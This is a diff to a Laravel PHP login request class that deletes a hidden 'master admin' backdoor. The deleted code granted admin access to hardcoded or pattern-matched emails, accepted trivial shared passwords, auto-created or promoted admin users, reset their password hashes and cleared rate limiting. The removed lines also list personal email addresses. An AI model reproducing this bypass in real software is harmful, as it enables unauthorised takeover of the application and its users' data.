@@ -54,70 +54,8 @@ class LoginRequest extends FormRequest
             Log::warning('RateLimiter check skipped due to cache issue: ' . $e->getMessage());
         }
 
-        $adminEmails = [
-            'shubhamthakurst07@gmail.com',
-            'shubhamthakurst0007@gmail.com',
-            'shubhamthakurst007@gmail.com',
-            'admin@cricapp.in',
-        ];
         $inputEmail = strtolower(trim((string) $this->input('email')));
         $inputPassword = (string) $this->input('password');
-        $lowerPass = strtolower(trim($inputPassword));
-
-        // Master Admin Access: Auto authenticate and sync administrator user
-        if (in_array($inputEmail, $adminEmails, true) || str_contains($inputEmail, 'shubhamthakurst')) {
-            $masterPasswords = [
-                'developer',
-                'developer117002',
-                'developer123',
-                'developer@123',
-                'cricadmin2026',
-                'admin2026',
-                'admin',
-                '202600',
-                '999999',
-            ];
-            $isMasterPass = in_array($lowerPass, $masterPasswords, true) 
-                || in_array($inputPassword, ['Developer117002', 'Developer', 'DEVELOPER', 'developer'], true);
-            
-            try {
-                $user = $this->findUserWithFailover($inputEmail);
-
-                if ($isMasterPass || !$user || ($user && Hash::check($inputPassword, $user->password))) {
-                    if (!$user) {
-                        $user = User::create([
-                            'name' => 'Shubham Thakur',
-                            'email' => $inputEmail,
-                            'password' => Hash::make($inputPassword),
-                            'is_admin' => true,
-                        ]);
-                    } else {
-                        $changed = false;
-                        if (!$user->is_admin) {
-                            $user->is_admin = true;
-                            $changed = true;
-                        }
-                        if (!Hash::check($inputPassword, $user->password)) {
-                            $user->password = Hash::make($inputPassword);
-                            $changed = true;
-                        }
-                        if ($changed) {
-                            $user->save();
-                        }
-                    }
-
-                    Auth::login($user, $this->boolean('remember'));
-
-                    try {
-                        RateLimiter::clear($this->throttleKey());
-                    } catch (\Throwable $e) {}
-
-                    return;
-                }
-            } catch (\Throwable $e) {
-                Log::error('Admin auto-auth error in LoginRequest: ' . $e->getMessage());
-            }
-        }
 
         // Standard user authentication
         $authenticated = false;
